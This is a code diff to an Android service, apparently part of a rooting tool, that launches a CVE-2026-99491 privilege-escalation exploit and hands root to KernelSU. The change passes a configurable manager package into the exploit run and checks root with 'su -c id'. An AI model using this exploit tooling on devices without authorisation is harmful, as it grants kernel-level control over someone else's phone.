@@ -1301,11 +1301,11 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         plan: List<String>,
         callback: IGhostlockCallback,
     ): Boolean {
-        if (plan.size != 2) {
+        if (plan.size != 3) {
             callback.onLog("<s> error: KSU handoff plan is malformed")
             return false
         }
-        val (payloadSpec, kmi) = plan
+        val (payloadSpec, kmi, managerPackage) = plan
         if (!Cve99491ModuleExtractor.isValidPayloadSpec(payloadSpec)) {
             callback.onLog("<s> error: KSU payload location is invalid")
             return false
@@ -1335,8 +1335,8 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
             callback.onLog("<s> error: bundled CVE-2026-99491 symbol asset is missing or unreadable")
             return false
         }
-        if (!Cve99491.isValidPackageName(context.packageName)) {
-            callback.onLog("<s> error: package name is not valid for the KSU handoff")
+        if (!Cve99491.isValidPackageName(managerPackage)) {
+            callback.onLog("<s> error: manager package name is not valid for the KSU handoff")
             return false
         }
         if (!Cve99491ServiceFs.createExclusive(
@@ -1613,8 +1613,13 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         if (!Regex("[A-Za-z0-9-]{1,128}").matches(bootId)) {
             return fail("invalid boot_id")
         }
-        if (variant == Cve99491Variant.KSU_HANDOFF && ksuPlan.size != 2) {
+        if (variant == Cve99491Variant.KSU_HANDOFF && ksuPlan.size != 3) {
             return fail("KSU handoff plan is malformed")
+        }
+        val handoffPackage = if (variant == Cve99491Variant.KSU_HANDOFF) {
+            ksuPlan[2]
+        } else {
+            context.packageName
         }
         val bootBefore = currentBootId()
         if (bootBefore != bootId) {
@@ -1652,7 +1657,7 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
             pb.redirectOutput(parentLog)
             pb.environment().apply {
                 clear()
-                putAll(Cve99491.fixedEnvironment(variant, runDir.path, context.packageName))
+                putAll(Cve99491.fixedEnvironment(variant, runDir.path, handoffPackage))
             }
             emitLog(callback, "<b> starting ${variant.route}: ${argv.joinToString(" ")}")
             val process = try {
@@ -1718,7 +1723,7 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
                 val proof = runCaptureDirect(
                     listOf("/data/adb/ksu/bin/su", "-c", "id"),
                     CVE99491_SU_TIMEOUT_MS,
-                    Cve99491.fixedEnvironment(variant, runDir.path, context.packageName),
+                    Cve99491.fixedEnvironment(variant, runDir.path, handoffPackage),
                 )
                 emitLog(callback, "<b> su -c id -> code=${proof.first}")
                 for (line in proof.second.lineSequence()) {
